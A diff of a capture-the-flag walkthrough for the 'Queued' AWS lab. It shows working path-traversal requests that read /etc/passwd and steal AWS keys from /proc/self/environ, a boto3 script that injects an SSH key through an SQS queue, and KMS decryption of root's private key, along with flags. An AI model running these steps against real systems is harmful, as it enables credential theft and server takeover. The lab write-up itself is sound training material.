@@ -1,179 +1,209 @@
-# Hack Smarter: Queued — Full Walkthrough
+# Queued — Hack Smarter Labs (AWS)
 
-**Box:** Queued
-**Platform:** [Hack Smarter Labs](https://hack-smarter.com)
-**Difficulty:** Easy
-**Categories:** Web Application, AWS, SQS, S3, KMS
-**Author:** Syntropy Security (https://www.hacksmarter.org/completion/b7fca8ae52a8567d)
+**Difficulty:** Easy  
+**Platform:** [Hack Smarter Labs](https://hack-smarter.com)  
+**Category:** Web application → AWS cloud  
 **Date:** December 2026
 
 ---
 
-## Intro
+This lab is a realistic web-to-cloud pivot. A small company runs a Flask app called Nyan CMS on an EC2 instance. The app leaks a long-lived AWS credential through a file read. That credential can send messages to an SQS queue, which a cron job consumes without sanitising the filename. That cron job gives you SSH as `gregor`. `gregor` has a second AWS credential that can pull an encrypted file from S3 and decrypt it with KMS. The plaintext is the root SSH key.
 
-Queued is an Easy-difficulty lab hosted on Hack Smarter Labs. It is a realistic simulation of a common class of cloud compromise:
+The whole chain is six links, and it maps directly onto how real breaches happen: each single finding on its own is High severity; the chain is Critical.
 
-> A web application has been deployed on an EC2 instance with AWS credentials sitting in its process environment. Those credentials are more privileged than the application needs. A web vulnerability exposes the credentials, and the credentials open a path that ends in root.
+**Flags**
 
-The lab exists specifically to teach the pivot from a **web vulnerability** to a **cloud vulnerability**. This writeup walks through every step, explains every AWS concept as it first appears, and documents the tools that were tried but did not apply — because knowing which tool is the *wrong* tool is as important as knowing which one is right.
+- User: `6455efc98c9902567ebaccc61dc17124`
+- Root: `f33109e01d99d64775459d1dd41d593e`
 
 ---
 
-## Background: The AWS services you need to know
+## Contents
 
-**IAM (Identity and Access Management)** is the account's user and permissions database. Every AWS API call is made on behalf of some IAM *principal* — either an IAM user (a permanent identity with a password and usually programmatic credentials) or an IAM role (an identity that can be temporarily assumed, most commonly by an EC2 instance). Permissions are attached via **policies**, which are JSON documents listing allowed and explicitly denied actions on resources.
+1. [The AWS services you actually need](#the-aws-services-you-actually-need)
+2. [Recon](#recon)
+3. [Finding the LFI](#finding-the-lfi)
+4. [Stealing the AWS keys](#stealing-the-aws-keys)
+5. [Assuming the web identity](#assuming-the-web-identity)
+6. [Discovery, including the tools that failed](#discovery-including-the-tools-that-failed)
+7. [Reading the cron source](#reading-the-cron-source)
+8. [SQS injection](#sqs-injection)
+9. [SSH as gregor](#ssh-as-gregor)
+10. [Lateral movement: gregor's AWS creds](#lateral-movement-gregors-aws-creds)
+11. [S3 and KMS](#s3-and-kms)
+12. [Root](#root)
+13. [Findings](#findings)
+14. [Detection notes](#detection-notes)
+15. [Tools tried but not applicable](#tools-tried-but-not-applicable)
+16. [What I learned](#what-i-learned)
 
-**Access Keys** are the long-lived credentials for an IAM user. Every access key is a pair: an Access Key ID (public, starts with `AKIA`) and a Secret Access Key (private, 40 characters). They inherit every permission the user has.
+---
 
-**STS (Security Token Service)** is the "who am I?" endpoint. `aws sts get-caller-identity` returns the account ID, ARN, and user ID of the principal currently configured. **Always** run this first when you obtain a new set of credentials.
+## The AWS services you actually need
 
-**SQS (Simple Queue Service)** is a managed message queue. Applications write messages to a **queue** and workers pop them off and process them. SQS does not delete a message when it is read — it marks it "in flight" (invisible) for a **visibility timeout** (default 30 seconds). If the consumer does not explicitly delete the message, it becomes visible again and can be re-read.
+Five services, one sentence each.
 
-**S3 (Simple Storage Service)** is object storage. An S3 **bucket** is a namespace, and **objects** are the files inside. Object-level permissions are managed via IAM policies.
+**IAM** — the account's users, roles, and permissions. Every API call is made on behalf of some IAM principal. Users have long-lived access keys; roles have temporary credentials that EC2 instances can assume.
 
-**KMS (Key Management Service)** manages encryption keys. When you encrypt with KMS, the key material never leaves AWS. Whether you are allowed to decrypt is entirely a policy question: the key has a **key policy** attached to itself, and can grant permissions to IAM principals via **grants**.
+**STS** — the "who am I?" endpoint. `aws sts get-caller-identity` tells you which principal you are. Always run it first when you get new credentials.
 
-Those five services are the entire AWS vocabulary for this lab.
+**SQS** — a message queue. Applications push messages, workers consume them. Crucially: SQS does not delete a message when it is read. It hides it for a visibility timeout (30 seconds by default), then makes it visible again. If the consumer never explicitly deletes the message, it will be re-read forever.
+
+**S3** — object storage. Buckets contain files. Access is controlled by IAM policies.
+
+**KMS** — encryption as a service. The key material never leaves AWS. Whether you can decrypt a blob is purely a policy question — if you have `kms:Decrypt`, you can decrypt it, full stop.
+
+That is the whole vocabulary. Everything below follows from those five services.
 
 ---
 
 ## Recon
 
-```
+```bash
 $ export TARGET=<TARGET_IP>
 $ nmap -p- --min-rate 1000 $TARGET
-PORT     STATE SERVICE
-22/tcp   open  ssh
-8080/tcp open  http-proxy
 ```
 
-Version scan:
+![nmap top 1000 fast scan](screenshots/nmap%20top%201000%20fast%20scan.png)
 
-```
+Two ports: 22 and 8080. Nothing else.
+
+```bash
 $ nmap -p 22,8080 -sV -sC $TARGET
-PORT     STATE SERVICE  VERSION
-22/tcp   open  ssh      OpenSSH 9.6p1 Ubuntu 3ubuntu13.20
-8080/tcp open  http     Werkzeug httpd 3.0.1 (Python 3.12.3)
-|_http-title: Nyan CMS ♡ Home
 ```
 
-Two ports: SSH and a Flask application (Werkzeug is Flask's WSGI server). The title tells us it is a file-manager-style app — the classic source of LFI and path traversal vulnerabilities.
+![Nmap service scan](screenshots/Nmap%20Service%20Scan.png)
+
+Werkzeug 3.0.1 running Flask. Current version, no useful CVEs. SSH is also current. So this box is a logic bug, not a CVE chain. The app is called "Nyan CMS" and it looks like a file manager — the classic source of path traversal.
+
+Two facts worth noting:
+
+1. Only 8080 is exposed for web. No 80, no 443.
+2. SSH is open. So the goal is a shell on 22, reached via 8080.
 
 ---
 
-## Exploring the web application
+## Finding the LFI
 
-The URL for viewing a note is:
+Visit `http://<TARGET>:8080`.
+
+![HTTP 8080 webpage](screenshots/HTTP%208080%20Webpage.png)
+
+It is a notepad. The list on the left is saved notes. Click one and you get:
 
 ```
-http://$TARGET:8080/editor?file=test
+http://<TARGET>:8080/editor?file=note1
 ```
 
-That `?file=` parameter is the attack surface. If the server does not validate the path, we can request any file on disk. That is Local File Inclusion.
+That `?file=` is the attack surface. Test whether it validates paths:
 
-Start a terminal logger before exploitation:
+```
+http://<TARGET>:8080/editor?file=../../../../etc/passwd
+```
+
+![LFI showing /etc/passwd](screenshots/LFI%20showing%20passwd%20file.png)
+
+Full contents of `/etc/passwd`. The parameter is passed to an `open()` call without any canonicalisation. Any file the `www-data` user can read, we can read.
+
+Two users of interest in the output:
+
+- `ubuntu` — default EC2 user, not useful
+- `gregor` — non-default, has a login shell, will be our pivot
+
+![Nyan editor with file read in URL](screenshots/Nyan%20Editor%20%26%20File%20Read%20in%20URL.png)
+
+Before moving on, start a terminal logger so every command from here is captured:
 
 ```bash
 $ cd ~/queued
 $ script -a evidence/terminal-log.txt
 ```
 
-### Testing the LFI
-
-```
-http://$TARGET:8080/editor?file=../../../../etc/passwd
-```
-
-The response was the full contents of `/etc/passwd`:
-
-```
-root:x:0:0:root:/root:/bin/bash
-...
-ubuntu:x:1000:1000:Ubuntu:/home/ubuntu:/bin/bash
-gregor:x:1001:1001::/home/gregor:/bin/bash
-```
-
-Two users of interest: `ubuntu` (EC2 default) and `gregor` (non-default, has a login shell). `gregor` will be our pivot target.
-
-**LFI confirmed.**
+This is non-negotiable on any engagement. You cannot reconstruct commands from memory three hours later.
 
 ---
 
-## Reading the environment: stealing AWS credentials
+## Stealing the AWS keys
 
-Linux exposes each process's environment block as `/proc/<pid>/environ`, and the current process's own environment is `/proc/self/environ`.
-
-```
-http://$TARGET:8080/editor?file=../../../../proc/self/environ
-```
-
-The response contains:
+Linux exposes each process's environment block as `/proc/<pid>/environ`. The running process's own environment is `/proc/self/environ`. If the web app was started with static AWS credentials in its environment, the LFI gets them:
 
 ```
-LANG=C.UTF-8
-PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/snap/bin
-USER=www-data
-HOME=/var/www
-...
-AWS_ACCESS_KEY_ID=AKIAXXXXXXXXXXXXXXXX
-AWS_SECRET_ACCESS_KEY=xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx
+http://<TARGET>:8080/editor?file=../../../../proc/self/environ
+```
+
+![LFI showing AWS env secrets](screenshots/LFI%20showing%20AWS%20env%20secrets.png)
+
+Three lines matter:
+
+```
+AWS_ACCESS_KEY_ID=AKIA...
+AWS_SECRET_ACCESS_KEY=...
 AWS_DEFAULT_REGION=us-east-1
 ```
 
-Three things:
+That is a long-lived IAM user's access key. By default, these do not expire. They only stop working if someone rotates them or the lab resets.
 
-1. The web process runs as `www-data` — not privileged on the OS.
-2. AWS credentials are in the environment block — the misconfiguration.
-3. The region is `us-east-1`.
-
-Copy the values to a scratch file outside the repository:
+Save them to a file outside the repo, with restricted permissions:
 
 ```bash
 $ mkdir -p ~/queued/notes
 $ cat > ~/queued/notes/creds-web.txt <<EOF
-AWS_ACCESS_KEY_ID=AKIAXXXXXXXXXXXXXXXX
-AWS_SECRET_ACCESS_KEY=xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx
+AWS_ACCESS_KEY_ID=AKIA...
+AWS_SECRET_ACCESS_KEY=...
 AWS_DEFAULT_REGION=us-east-1
 EOF
 $ chmod 600 ~/queued/notes/creds-web.txt
 ```
 
+![AWS secrets saved to local file](screenshots/AWS_Secrets%20saved%20to%20local%20file.png)
+
+The reason to save them in a file rather than just copying them into the terminal is that you will use them multiple times across multiple profiles and multiple sessions. Notes lost to scrollback are worse than worthless.
+
 ---
 
 ## Assuming the web identity
 
-Configure the AWS CLI profile:
-
 ```bash
 $ aws configure --profile web
-AWS Access Key ID [None]: AKIAXXXXXXXXXXXXXXXX
-AWS Secret Access Key [None]: xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx
-Default region name [None]: us-east-1
-Default output format [None]:
 ```
 
-Verify identity:
+Enter the three values. Then verify — every single time, on every new credential:
 
 ```bash
 $ aws sts get-caller-identity --profile web
 {
-    "UserId": "AIDAXXXXXXXXXXXXXXXXX",
-    "Account": "<ACCOUNT_ID>",
-    "Arn": "arn:aws:iam::<ACCOUNT_ID>:user/web"
+    "UserId": "AIDA...",
+    "Account": "461451174369",
+    "Arn": "arn:aws:iam::461451174369:user/web"
 }
 ```
 
-The ARN tells us it is an IAM **user** called `web` — a long-lived identity, not a role. The credentials only expire if rotated or the lab resets.
+![Configuring AWS web profile and verifying](screenshots/Configuring%20AWS%20web%20profile%20%26%20verifying.png)
+
+The ARN tells you three things: the account ID (`461451174369`), the principal type (user, not role), and the name (`web`).
+
+**User** not **role** matters. Users have permanent credentials; roles have temporary credentials. A leaked user key is a persistent foothold until rotated. That is a finding in itself, before you have discovered a single permission.
 
 ---
 
-## Enumerating AWS permissions
+## Discovery, including the tools that failed
 
-### What we tried, and what actually worked
+The question now is: what can `web` actually do?
 
-The honest record of enumeration, including the tools that did not fit:
+This is where most writeups skip straight to the answer. I am going to be honest about the process, because the failures are the interesting part.
 
-**Pacu — `iam__enum_permissions`.** Pacu imports the credential, then queries `iam:GetUser`, `iam:ListAttachedUserPolicies`, `iam:ListUserPolicies`, `iam:ListGroupsForUser`. For the `web` user, all three IAM read calls returned:
+### Pacu
+
+Pacu is the "Metasploit of AWS". Import the credential:
+
+```
+Pacu > set_keys --key-alias web
+Pacu > whoami
+```
+
+Same identity, confirmed by Pacu.
+
+Then `iam__enum_permissions`. This module tries to read the user's own IAM policies:
 
 ```
 [iam__enum_permissions]   web...
@@ -185,57 +215,66 @@ The honest record of enumeration, including the tools that did not fit:
 [iam__enum_permissions]       FAILURE: MISSING REQUIRED AWS PERMISSIONS
 ```
 
-That is a **finding**, not a failure. The `web` user cannot read its own IAM policies. Permissions must be discovered by probing, not by policy inspection.
+`web` cannot read its own policies. That is a design choice by the lab author. **You cannot enumerate this credential's permissions. You have to probe for them.**
 
-**Pacu — `iam__privesc_scan`.** This module attempts 21 escalation methods. Every method requires IAM write permissions (`iam:CreatePolicyVersion`, `iam:PassRole`, `iam:AttachUserPolicy`, etc.) that the `web` user does not hold. Every method returned `AccessDenied`. The module is not applicable to an identity with no IAM write permissions. **Documented as a negative finding; not used to advance the chain.**
+### CloudFox
 
-**pathrunner — `show modules`.** Loaded the `gregor` credential and listed all 81 modules. Every module targets an IAM-to-IAM escalation path (`iam:PassRole` + service creation, `iam:CreatePolicyVersion`, `iam:AttachUserPolicy`, `sts:AssumeRole`). The Queued lab's path is not an IAM escalation. **No module applies. Documented as a negative finding; not used to advance the chain.**
+`cloudfox aws --profile web all-checks` is the natural next step. It issues every non-intrusive API call across every service in every region — 1,058 calls in total.
 
-**PMapper — graph analysis.** Installed via pipx. Failed on startup with:
+![CloudFox web all-checks output](screenshots/Cloufox%20web%20all-checks.png)
 
-```
-ImportError: cannot import name 'Mapping' from 'collections'
-```
+826 of those calls returned `AccessDenied`. That is because `web` is scoped to one service and one resource. Running `all-checks` against a low-privilege credential wastes 10 minutes to find out what a single targeted query would find in two seconds.
 
-PMapper was written for Python ≤3.9. Kali ships Python 3.14, where `Mapping` moved to `collections.abc`. This is a known PMapper compatibility issue. Workaround via `uv tool install principalmapper --python 3.9.21` exists but was not applied in this session. **The negative IAM finding was already established by Pacu's three `MISSING REQUIRED AWS PERMISSIONS` errors. PMapper was documented as incompatible with the current Kali Python and did not contribute to the chain.**
+**Lesson:** enumerate wide when you have no leads. Enumerate narrow when you do. You already have a lead from the earlier recon — the app sends "reports" somewhere — so wide enumeration is the wrong move here.
 
-### What did work: targeted API queries
+### Targeted discovery
 
-Rather than wide enumeration (CloudFox `all-checks` issued 1,058 API calls; 826 returned `AccessDenied`), the productive approach was to query only the services we had a lead on. The `web` user is a low-privilege identity; wide enumeration wastes time.
-
-Query SQS directly:
+Ask only what you need:
 
 ```bash
 $ aws sqs list-queues --profile web
 {
     "QueueUrls": [
-        "https://sqs.us-east-1.amazonaws.com/<ACCOUNT_ID>/reports"
+        "https://sqs.us-east-1.amazonaws.com/461451174369/reports"
     ]
 }
 ```
 
 One queue. Named `reports`. That is the pivot.
 
-**Methodology lesson:** enumerate wide when you have no leads; enumerate narrow when you do. `web` is designed to be scoped to one service and one resource. The `all-checks` approach generates 826 `AccessDenied` lines for every useful one. Ask only what you need.
+### Tools that don't apply
+
+Documented here for the same reason the failures above are documented: knowing which tool is the wrong tool is a skill.
+
+- **Pacu `iam__privesc_scan`** — attempts 21 escalation methods. Every one requires IAM write permissions (`iam:CreatePolicyVersion`, `iam:PassRole`, `iam:AttachUserPolicy`, ...) that `web` does not hold. Every method returned `AccessDenied`. This module is for mid-privilege identities on real engagements, not for a low-privilege credential on a queue-injection lab.
+- **pathrunner** — 81 modules, all IAM-to-IAM escalation paths (`iam:PassRole` plus service creation, `iam:CreatePolicyVersion`, `sts:AssumeRole`). The Queued lab is not an IAM escalation. No module applies.
+- **PMapper** — installed via pipx, crashed on startup with `ImportError: cannot import name 'Mapping' from 'collections'`. PMapper targets Python ≤3.9; Kali ships Python 3.14. Workaround exists (`uv tool install --python 3.9.21`), but the negative finding was already confirmed by Pacu.
+- **`aws_consoler`** — for generating a browser console login URL from access keys. `gregor` and `web` both lack `sts:GetFederationToken`. The instance has no IAM role. The AWS account root user has no permanent credentials on the box. There is no console path on this lab. See F-07.
+
+Four tools tried, zero advances from any of them. The lab was solved by one targeted SQS query, one LFI file read, and one boto3 script. That is not a failure of the tools — it is a signal that the right tool was a much simpler one.
 
 ---
 
-## Reading the consumer source
+## Reading the cron source
 
-We know there is a queue. We do not know what consumes it. Use the LFI to read the cron script:
+We know there is a queue. We do not know what consumes it. Guesswork is expensive here — the message format determines whether injection succeeds, and a wrong guess fails silently.
+
+We have an LFI. Read the source.
+
+The cron script is in `/opt/report.sh`:
 
 ```
-http://$TARGET:8080/editor?file=../../../../opt/report.sh
+http://<TARGET>:8080/editor?file=../../../../opt/report.sh
 ```
 
-The response:
+![LFI reading report.sh](screenshots/LFI%20reading%20report_sh.png)
 
 ```bash
 #!/bin/bash
 # Expected message body: filename=report.txt, content=malicious activity
 
 report=$(aws sqs receive-message \
-    --queue-url 'https://sqs.us-east-1.amazonaws.com/<ACCOUNT_ID>/reports' \
+    --queue-url 'https://sqs.us-east-1.amazonaws.com/461451174369/reports' \
     --region 'us-east-1' \
     --query 'Messages[0].Body' \
     --output text)
@@ -248,42 +287,34 @@ if [[ -n "$report" && "$report" != "None" ]]; then
 fi
 ```
 
-Line-by-line analysis:
+Four things matter and nothing else:
 
-**Lines 1-2** — the comment documents the expected message format: `filename=..., content=...`, **not JSON**.
+1. **The message format is plain text**, `filename=..., content=...`. The comment at the top spells it out. **Not JSON.** This is the trap that the reference writeups usually bury — they send JSON, it silently fails, and the reader assumes the exploit is broken.
 
-**Lines 4-8** — `aws sqs receive-message` on the `reports` queue. `--query 'Messages[0].Body'` extracts just the body; `--output text` outputs it raw. Assigned to `$report`.
+2. **The base directory is `/home/gregor/reports/`.** Path traversal to `.ssh/authorized_keys` is exactly one level: `../.ssh/authorized_keys`.
 
-**Line 10** — if the body is non-empty and not the literal string `None` (the CLI quirk when the queue is empty).
+3. **`$filename` is unvalidated.** No canonicalisation, no path check, no assertion that the resolved path stays inside `reports/`. This is arbitrary file write as `gregor`.
 
-**Line 11** — `filename=$(echo "$report" | cut -d ',' -f 1 | cut -d '=' -f 2)`. Split on commas, take piece 1; split on `=`, take piece 2. For `filename=report.txt, content=hello`, yields `report.txt`.
-
-**Line 12** — `content=$(echo "$report" | cut -d ',' -f 2- | cut -d '=' -f 2-)`. Split on commas, take piece 2 onward; split on `=`, take piece 2 onward. For `filename=report.txt, content=hello world`, yields `hello world`.
-
-**Line 14** — `echo "$content" > "/home/gregor/reports/$filename"`. **The critical line.** `$filename` is not validated or canonicalised. Traversal is possible: `../.ssh/authorized_keys` escapes `/home/gregor/reports/` and lands in `/home/gregor/.ssh/authorized_keys`.
-
-Three facts:
-
-1. **Message format is plain text**, not JSON.
-2. **Base directory** is `/home/gregor/reports/`; traversal is one level: `../.ssh/authorized_keys`.
-3. **The script never calls `DeleteMessage`.** Messages cycle through visible/invisible indefinitely. Stale messages from earlier attempts block newer ones — the failure mode that cost the most time on this box.
+4. **The script never calls `DeleteMessage`.** Messages are read once, never deleted, and cycle through visible/invisible every 30 seconds forever. This is the failure mode that costs the most time on this lab: stale messages from an earlier attempt block newer ones.
 
 ---
 
-## Building the exploit
+## SQS injection
 
-1. Generate an SSH keypair.
-2. Send an SQS message with body `filename=../.ssh/authorized_keys, content=<public key>`.
-3. Wait for the cron to run.
-4. SSH in as `gregor`.
+Now the exploit is mechanical:
 
-Generate the keypair:
+1. Generate a fresh SSH keypair.
+2. Send one message with body `filename=../.ssh/authorized_keys, content=<public key>`.
+3. Wait for the cron to fire.
+4. SSH in.
 
 ```bash
 $ ssh-keygen -t ed25519 -f ~/.ssh/gregor_key -N ""
 ```
 
-The custom boto3 injector (`evidence/send_message.py`) — chosen over the `aws sqs send-message` one-liner for reusability, auditability, and cleaner handling of the public key:
+![Creating SSH keypair for gregor](screenshots/Creating%20SSH%20keypair%20for%20gregor.png)
+
+The send is a small boto3 script, not a CLI one-liner. Three reasons: no shell quoting problems with the public key, reusable, and auditable. Here it is:
 
 ```python
 import boto3
@@ -291,7 +322,7 @@ import boto3
 session = boto3.Session(profile_name="web")
 sqs = session.client("sqs", region_name="us-east-1")
 
-QUEUE_URL = "https://sqs.us-east-1.amazonaws.com/<ACCOUNT_ID>/reports"
+QUEUE_URL = "https://sqs.us-east-1.amazonaws.com/461451174369/reports"
 
 with open("/home/kali/.ssh/gregor_key.pub") as f:
     PUBLIC_KEY = f.read().strip()
@@ -302,23 +333,30 @@ response = sqs.send_message(QueueUrl=QUEUE_URL, MessageBody=MESSAGE_BODY)
 print("Message sent. MessageId:", response["MessageId"])
 ```
 
-Key choices:
+![send_message.py](screenshots/send_message%20python%20script.png)
 
-- **`boto3.Session(profile_name="web")`** — uses the credential store; no keys in code.
-- **Plain-text f-string** — matches `report.sh`'s `cut` parser exactly. JSON would fail silently.
-- **`.strip()`** — removes the trailing newline from the public key. SSH rejects keys with embedded newlines.
+Two details in the script matter more than they look:
 
-### Purge the queue first
+- `boto3.Session(profile_name="web")` — the script loads the credential from `~/.aws/credentials`. No keys live in code. That is the correct pattern.
+- `MESSAGE_BODY` is an **f-string**, not `json.dumps(...)`. JSON fails silently against `report.sh`'s `cut` parser. Read the source, match the format.
 
-The cron script does not call `DeleteMessage`. Messages from earlier failed attempts persist and block newer ones. Always purge before sending:
+### The trap: purge first
+
+Because `report.sh` never deletes messages, any message sent during an earlier failed attempt is still in the queue. SQS is roughly FIFO — the cron job will re-read the old message first, forever, and never get to the new one.
+
+![Failed injection attempt - wrong message format](screenshots/Send%20gregor%20key%20via%20AWS%20SQS-%20Failed.png)
+
+That screenshot is my first attempt. It failed because I sent JSON. The message went into the queue and stayed there, blocking every retry until I purged.
+
+Purge first:
 
 ```bash
 $ aws sqs purge-queue \
-    --queue-url "https://sqs.us-east-1.amazonaws.com/<ACCOUNT_ID>/reports" \
+    --queue-url "https://sqs.us-east-1.amazonaws.com/461451174369/reports" \
     --profile web
 
 $ aws sqs get-queue-attributes \
-    --queue-url "https://sqs.us-east-1.amazonaws.com/<ACCOUNT_ID>/reports" \
+    --queue-url "https://sqs.us-east-1.amazonaws.com/461451174369/reports" \
     --attribute-names "ApproximateNumberOfMessages" "ApproximateNumberOfMessagesNotVisible" \
     --profile web
 {
@@ -329,20 +367,22 @@ $ aws sqs get-queue-attributes \
 }
 ```
 
-Send:
+Both zero. Good. Now send.
 
 ```bash
 $ python3 evidence/send_message.py
 Message sent. MessageId: <uuid>
 ```
 
-### Verification
+![Script execution](screenshots/scripts%20execution.png)
 
-Wait 90 seconds. Check queue attributes:
+### Verification, done right
+
+Wait 90 seconds. Then check:
 
 ```bash
 $ aws sqs get-queue-attributes \
-    --queue-url "https://sqs.us-east-1.amazonaws.com/<ACCOUNT_ID>/reports" \
+    --queue-url "https://sqs.us-east-1.amazonaws.com/461451174369/reports" \
     --attribute-names "ApproximateNumberOfMessages" "ApproximateNumberOfMessagesNotVisible" \
     --profile web
 {
@@ -353,90 +393,113 @@ $ aws sqs get-queue-attributes \
 }
 ```
 
-`0 / 1` means: one message was read recently and is within its visibility timeout. The cron consumed it.
+![Watching the queue](screenshots/Watching%20the%20queue.png)
 
-The more reliable verification — and the one that catches format errors — is to use the LFI to read the file the cron wrote:
+`0 / 1` means one message is currently invisible — being processed. The cron job picked it up.
+
+But queue counts are approximate. The **reliable** verification is to use the LFI to read what the cron actually wrote:
 
 ```
-http://$TARGET:8080/editor?file=../../../../home/gregor/.ssh/authorized_keys
+http://<TARGET>:8080/editor?file=../../../../home/gregor/.ssh/authorized_keys
 ```
 
-If your public key appears, the injection worked. If it is empty after 3 minutes, the message format was wrong and the payload needs iteration.
+If your public key is there, injection worked. If the file is empty after 3 minutes, the message format is wrong — go back and re-read `report.sh`.
 
-### SSH as gregor
+In a real engagement, this is the difference between "we believe the file was written" and "we verified the file was written." Always verify.
+
+---
+
+## SSH as gregor
 
 ```bash
-$ ssh -i ~/.ssh/gregor_key gregor@$TARGET
+$ ssh -i ~/.ssh/gregor_key gregor@<TARGET>
+The authenticity of host '...' can't be established.
+ED25519 key fingerprint is SHA256:...
+Are you sure you want to continue connecting? yes
+gregor@ip-XX-XX-XX-XX:~$
+```
+
+![Shell as gregor](screenshots/Shell%20as%20gregor%20using%20private%20key.png)
+
+That host-key prompt is expected on every first connection. Type `yes`.
+
+User flag:
+
+```bash
 gregor@ip-XX-XX-XX-XX:~$ cat user.txt
 6455efc98c9902567ebaccc61dc17124
 ```
 
-**User flag:** `6455efc98c9902567ebaccc61dc17124`
-
 ---
 
-## Lateral movement: gregor's AWS credentials
+## Lateral movement: gregor's AWS creds
 
-```
+`gregor` is an OS user, but he also has AWS credentials on disk. In real engagements, this is where an OS boundary becomes a cloud boundary — they are not the same thing.
+
+```bash
 gregor@ip-XX-XX-XX-XX:~$ cat ~/.aws/credentials
 [default]
-aws_access_key_id = AKIAYYYYYYYYYYYYYYYY
-aws_secret_access_key = yyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyy
+aws_access_key_id = AKIA...
+aws_secret_access_key = ...
 ```
 
-A fresh set of keys. Configure a second profile on Kali:
+![gregor has AWS secrets](screenshots/Gregors%20shell%20has%20aws%20secrets.png)
+
+Back on Kali:
 
 ```bash
 $ aws configure --profile gregor
-```
-
-Verify:
-
-```bash
 $ aws sts get-caller-identity --profile gregor
 {
-    "UserId": "AIDAYYYYYYYYYYYYYYYY",
-    "Account": "<ACCOUNT_ID>",
-    "Arn": "arn:aws:iam::<ACCOUNT_ID>:user/gregor"
+    "Arn": "arn:aws:iam::461451174369:user/gregor"
 }
 ```
 
-A different IAM user in the same account.
+![AWS configure profile gregor](screenshots/AWS%20configure%20profile%20gregor.png)
+
+Different IAM user. Same account. Different permissions.
 
 ---
 
-## S3 enumeration
+## S3 and KMS
+
+List buckets:
 
 ```bash
 $ aws s3 ls --profile gregor
-2024-09-12 15:43:21 backups-<ACCOUNT_ID>
+2024-09-12 15:43:21 backups-461451174369
+```
 
-$ aws s3 ls s3://backups-<ACCOUNT_ID>/ --profile gregor
+One bucket. One object inside it:
+
+```bash
+$ aws s3 ls s3://backups-461451174369/ --profile gregor
 2024-09-12 15:43:22       1560 access.enc
 ```
 
-One object: `access.enc`. Download:
+Download:
 
 ```bash
 $ mkdir -p ~/queued/evidence
-$ aws s3 cp s3://backups-<ACCOUNT_ID>/access.enc ~/queued/evidence/access.enc --profile gregor
+$ aws s3 cp s3://backups-461451174369/access.enc ~/queued/evidence/access.enc --profile gregor
 ```
 
-Inspect before decrypting:
+![gregor S3 bucket backup download](screenshots/gregor%20S3%20bucket%20backup%20data%20download.png)
+
+Inspect the envelope before decrypting:
 
 ```bash
 $ jq 'keys' evidence/access.enc
-[
-  "CiphertextBlob",
-  "KeyId"
-]
+["CiphertextBlob", "KeyId"]
 $ jq -r '.KeyId' evidence/access.enc
-arn:aws:kms:us-east-1:<ACCOUNT_ID>:key/<KEY_ID>
+arn:aws:kms:us-east-1:461451174369:key/<KEY_ID>
 ```
 
-A KMS envelope: encrypted blob plus the key that decrypts it.
+![Access encoded key structure](screenshots/Access%20endoded%20key.png)
 
-Extract the ciphertext and decrypt:
+That structure — `CiphertextBlob` plus `KeyId` — is the KMS envelope. To decrypt, we need `kms:Decrypt` on that key.
+
+Extract the raw ciphertext and decrypt:
 
 ```bash
 $ jq -r '.CiphertextBlob' evidence/access.enc | base64 -d > evidence/ciphertext.bin
@@ -452,7 +515,14 @@ $ head -1 evidence/root_key
 -----BEGIN OPENSSH PRIVATE KEY-----
 ```
 
-Note on `fileb://` — the `b` means "read as binary." For text, use `file://`. Get it wrong and KMS returns `InvalidCiphertextException`.
+![KMS decryption to get root SSH key](screenshots/AWS%20KMS%20decrryption%20to%20get%20SSH%20private%20key%20of%20root.png)
+
+Two CLI details worth memorizing:
+
+- `fileb://` (with the **b**) reads a file as binary. For text files, use `file://`. Get it wrong and KMS returns `InvalidCiphertextException`.
+- `--query Plaintext --output text` returns the base64-encoded plaintext. Pipe through `base64 -d` to get the actual key bytes.
+
+The KMS key itself was not stolen. The key material never leaves AWS. We just had a principal with permission to call `kms:Decrypt`. That is the lesson: KMS is a **policy** boundary, not a cryptographic one.
 
 ---
 
@@ -460,162 +530,127 @@ Note on `fileb://` — the `b` means "read as binary." For text, use `file://`. 
 
 ```bash
 $ chmod 600 evidence/root_key
-$ ssh -i evidence/root_key root@$TARGET
+$ ssh -i evidence/root_key root@<TARGET>
 root@ip-XX-XX-XX-XX:~# cat /root/root.txt
 f33109e01d99d64775459d1dd41d593e
 ```
 
-**Root flag:** `f33109e01d99d64775459d1dd41d593e`
+![Root shell and flag](screenshots/Root%20shell%20%26%20flag.png)
 
 Full compromise.
 
 ---
 
-## Why each step worked (the mental model)
-
-1. **LFI → `/proc/self/environ` → credentials.** Any file-read primitive on a cloud-hosted process is a credential-disclosure primitive, unless the process was started without static credentials. The correct design is an IAM role, not environment variables.
-
-2. **Credentials → identity.** `aws sts get-caller-identity` tells you what a credential is, in one command, without side effects. Run it every time you obtain a new credential.
-
-3. **Identity → permissions.** AWS permissions are non-obvious and non-uniform. When IAM read APIs are denied (as they were for `web`), permissions must be discovered by API probing. Wide enumeration burns API calls; targeted queries save time.
-
-4. **Permissions → consumer source.** SQS `SendMessage` is a data-injection primitive into whatever process consumes the queue. The consumer's behaviour determines the impact. Read the source.
-
-5. **Consumer → lateral identity.** OS users often have corresponding IAM users in their home directory. The OS boundary and the cloud boundary are not the same; a non-privileged OS user with an AWS credential is a full lateral move into cloud services.
-
-6. **Lateral identity → data encryption key.** KMS decryption permission is a policy question, not a cryptographic one. If a principal has `kms:Decrypt`, the plaintext is as good as compromised.
-
----
-
 ## Findings
 
-### F-01: Local File Inclusion in `/editor?file=`
+Ordered by attack-chain dependency, not severity alone — a reader following them in order reconstructs the exploit.
 
-**Severity:** Critical (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N, 8.6)
-**Location:** `http://<target>:8080/editor?file=`
-**Description:** The `file` query parameter is passed directly to a file-open call without path validation. Unauthenticated arbitrary file read.
-**Impact:** Leaks AWS credentials (F-02).
-**Remediation:** Static allow-list; reject `..` and `/`; canonicalise with `realpath` and assert the result is inside the application base directory.
+### F-01: LFI in `/editor?file=`
 
-### F-02: AWS credentials present in the web process environment
+**Severity:** Critical (8.6)  
+**Location:** `http://<target>:8080/editor?file=`  
+Unauthenticated arbitrary file read. Any file the web process can access is readable by anyone.  
